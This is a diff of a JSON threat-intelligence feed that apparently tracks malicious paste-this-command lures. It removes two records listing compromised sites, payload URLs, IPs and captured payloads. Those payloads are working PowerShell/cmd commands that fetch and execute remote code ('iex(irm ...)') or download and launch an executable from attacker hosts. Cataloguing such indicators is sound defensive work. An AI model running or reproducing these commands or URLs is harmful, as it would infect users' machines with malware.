@@ -606,56 +606,5 @@
     ],
     "ReportId": "cmx634rz80and0omlx2a48cj6",
     "ScannedAt": "2026-12-02T12:11:25.782000+00:00"
-  },
-  {
-    "UrlDomain": "bornxplorer.com",
-    "DeliveryUrl": [
-      "hotelcapodistella-elba.com"
-    ],
-    "PayloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmx5yls7v0ali0omloadflcrb",
-    "ScannedAt": "2026-12-02T10:04:41.133000+00:00"
-  },
-  {
-    "UrlDomain": "eduplatform.it",
-    "DeliveryUrl": [
-      "js-server.beer",
-      "woodland-furniture.com"
-    ],
-    "PayloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "IP": [
-      "89.116.38.242"
-    ],
-    "Related": [
-      {
-        "Value": "iture.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "ResolvedDownloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "ReportId": "cmx5ylitv0aky0oml56q440ks",
-    "ScannedAt": "2026-12-02T10:04:29.026000+00:00"
   }
 ]
